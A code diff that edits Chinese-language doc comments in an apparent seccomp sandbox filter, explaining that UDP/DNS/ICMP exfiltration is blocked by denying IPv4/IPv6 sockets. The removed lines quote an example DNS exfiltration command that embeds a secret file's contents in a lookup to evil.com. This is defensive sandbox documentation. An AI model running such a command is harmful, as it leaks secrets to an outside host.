@@ -11,12 +11,9 @@
 //!
 //! ## UDP/DNS 边界
 //!
-//! landlock ABI4 网络原语仅覆盖 TCP（bind/connect），UDP/DNS/ICMP 残留外泄
-//! 通道（如 `dig $(cat secret).evil.com`）由本过滤器的**参数化规则**封堵：
-//! `socket(AF_INET)`/`socket(AF_INET6)` 拒绝（2026-08-28收尾）。
-//! `AF_UNIX` 不受影响（沙箱内本地 IPC 是合法需求）。web 工具在主进程内执行
-//! 不经 seccomp（沙箱只作用于 spawn 的子进程），其 DNS 解析-连接 IP pinning
-//! （`minicoding-tools::web`）在应用层另行处理。
+//! landlock ABI4 网络原语仅覆盖 TCP（bind/connect），UDP/DNS/ICMP 外泄通道
+//! 由本过滤器的参数化规则封堵：`socket(AF_INET)`/`socket(AF_INET6)` 拒绝。
+//! `AF_UNIX` 保持放行以支持沙箱内本地 IPC。web 工具在主进程执行不受影响。
 //! ## 与 pre_exec 的协作方式
 //!
 //! libseccomp 的 filter 构建（`new`/`add_arch`/`add_rule`）与加载（`load`）
